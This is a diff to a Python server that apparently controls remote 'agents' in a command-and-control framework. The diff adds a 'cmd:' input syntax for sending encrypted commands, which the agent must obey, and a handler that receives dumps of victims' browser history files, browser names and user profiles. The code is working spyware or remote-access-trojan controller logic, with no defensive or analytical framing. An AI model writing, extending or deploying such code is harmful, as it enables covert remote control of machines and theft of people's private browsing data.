@@ -152,6 +152,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                 else:
                     conn.send(ConvertToClientReadableMessage(encrypt(b"VALID<|:|>" + id.encode(), symmetricKey)).decode().encode('utf-8'))
             elif MsgType == "ProtoBuf":
+                Protobuftype = output.split(":")[2]
                 print("Size: " + size)
                 total_received = 0
                 full_output = b""
@@ -162,18 +163,33 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     full_output += data
                     total_received += len(data)
                 outputb = decrypt(ConvertToReadableMessage(full_output.decode()).encode(), symmetricKey)
-                outputt = Serialize_pb2.SimpleStringOutput()
-                outputt.ParseFromString(outputb)
-                print("Condition: " + outputt.RuleIndicator.Condition)
-                print("Action: " + outputt.RuleIndicator.Action)
-                print(f"Output: {outputt.Output}")
-
+                if Protobuftype == "SimpleStringOutput":
+                    outputt = Serialize_pb2.SimpleStringOutput()
+                    outputt.ParseFromString(outputb)
+                    print("Output: " + outputt.Output)
+                    print("Condition: " + outputt.RuleIndicator.Condition)
+                    print("Action: " + outputt.RuleIndicator.Action)
+                elif Protobuftype == "HistoryDumpOutput":
+                    outputt = Serialize_pb2.HistoryDumpOutput()
+                    outputt.ParseFromString(outputb)
+                    print("Browser Name: " + outputt.BrowserName)
+                    print("User Profile: " + outputt.UserProfile)
+                    print("History File Size: " + str(len(outputt.HistoryFile)))
 
 def CommandTheAgent(conn, symmetricKey):
     t = threading.Thread(target = ReceiveCommandOutputOrProtoBufMessage, args = (conn, symmetricKey))
     t.start()
     for i in range(5):
-        conn.send(ConvertToClientReadableMessage(encrypt(b"INTERRUPT_OBEY_TO_SERVER<|:|>" + f"{i}".encode() + b"<|:|>" + input(f"Command No{i} : ").encode(), symmetricKey)).decode().encode('utf-8'))
+        try:
+            inputt = input(f"> ")
+            inputType = inputt.split(":")[0]
+            inputParam = inputt.split(":")[1]
+            if inputType == "cmd":
+                conn.send(ConvertToClientReadableMessage(encrypt(b"INTERRUPT_OBEY_TO_SERVER<|:|>" + f"{i}".encode() + b"<|:|>" + inputParam.encode(), symmetricKey)).decode().encode('utf-8'))
+            else:
+                print("Invalid command format. Use <type>:<parameter>")
+        except Exception:
+            print("Invalid command format. Use <type>:<parameter>")
 
 def main(oldKey):
     isFinished = False
@@ -265,7 +281,7 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 12 && Clock.Hour == 14]{Test.Print(The best); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 11 && Clock.Hour == 17]{Test.Print(The best); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
                                 elif msg1 == oldKey:
                                     print("Old key matched")
